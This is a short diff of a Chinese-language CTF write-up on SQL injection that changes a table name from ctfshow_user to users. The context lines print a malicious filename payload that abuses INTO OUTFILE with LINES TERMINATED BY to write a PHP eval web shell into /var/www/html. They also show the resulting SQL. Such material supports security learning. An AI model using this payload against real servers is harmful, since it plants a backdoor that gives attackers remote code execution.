@@ -71,7 +71,7 @@ verification:
 假设后端查询：
 
 ```sql
-SELECT * FROM ctfshow_user INTO OUTFILE '/var/www/html/dump/{$filename}';
+SELECT * FROM users INTO OUTFILE '/var/www/html/dump/{$filename}';
 ```
 
 恶意文件名与生成的 SQL：
@@ -81,7 +81,7 @@ filename=1.php' lines terminated by '<?php eval($_POST[1]);?>'#
 ```
 
 ```sql
-SELECT * FROM ctfshow_user INTO OUTFILE '/var/www/html/dump/1.php'
+SELECT * FROM users INTO OUTFILE '/var/www/html/dump/1.php'
 LINES TERMINATED BY '<?php eval($_POST[1]);?>'#
 ```
 
